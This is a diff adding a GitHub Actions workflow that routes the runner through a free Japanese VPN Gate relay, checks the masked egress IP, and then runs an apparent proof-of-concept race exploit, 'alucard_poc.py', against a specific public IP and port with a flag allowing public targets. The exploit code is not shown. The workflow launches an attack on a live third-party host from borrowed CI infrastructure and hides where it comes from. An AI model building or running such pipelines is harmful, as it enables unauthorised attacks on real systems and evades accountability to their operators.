@@ -1,0 +1,65 @@
+name: vpn-egress-race
+on:
+  push:
+  workflow_dispatch:
+
+jobs:
+  vpn:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: install openvpn
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq openvpn
+
+      - name: vpn-connect
+        run: |
+          curl -s -m 40 "https://www.vpngate.net/api/iphone/" -o /tmp/vg.csv
+          wc -c /tmp/vg.csv
+          python3 - <<'PY'
+          import base64
+          lines = open('/tmp/vg.csv', encoding='utf-8', errors='ignore').read().splitlines()
+          rows = [l.split(',') for l in lines if l and not l.startswith('*') and not l.startswith('#')]
+          cands = []
+          for r in rows:
+              if len(r) >= 15 and r[6] == 'JP':
+                  try: score = int(r[2])
+                  except Exception: score = 0
+                  cands.append((score, r[1], r[14]))
+          cands.sort(reverse=True)
+          n = 0
+          for sc, ip, b64 in cands[:6]:
+              try: cfg = base64.b64decode(b64).decode('utf-8', errors='ignore')
+              except Exception: continue
+              if 'auth-user-pass' in cfg:
+                  cfg = cfg.replace('auth-user-pass', 'auth-user-pass /tmp/vpnauth')
+              open(f'/tmp/vpn{n}.ovpn', 'w').write(cfg)
+              print(n, ip, sc)
+              n += 1
+          print('wrote', n)
+          PY
+          printf 'vpn\nvpn\n' > /tmp/vpnauth
+          for i in 0 1 2 3 4 5; do
+            [ -f /tmp/vpn$i.ovpn ] || continue
+            echo "== trying vpn$i"
+            sudo openvpn --config /tmp/vpn$i.ovpn --daemon --log /tmp/ovpn.log --writepid /tmp/ovpn.pid || true
+            for n in $(seq 1 15); do sleep 2; ip -4 addr show tun0 2>/dev/null | grep -q 'inet ' && break; done
+            if ip -4 addr show tun0 2>/dev/null | grep -q 'inet '; then echo "CONNECTED vpn$i"; break; fi
+            echo "--- openvpn log tail"; tail -5 /tmp/ovpn.log || true
+            sudo pkill -x openvpn || true; sleep 1
+          done
+          ip -4 addr show tun0 || true
+          echo "vpn egress: $(curl -4 -s --max-time 15 https://ifconfig.me || true)"
+
+      - name: acceptance
+        run: sudo python3 scripts/accept.py | tee accept.log
+
+      - name: race
+        run: sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
+
+      - name: summary
+        if: always()
+        run: |
+          echo "=== accept.log ==="; cat accept.log 2>/dev/null || true
+          echo "=== race.log (tail 60) ==="; tail -60 race.log 2>/dev/null || true
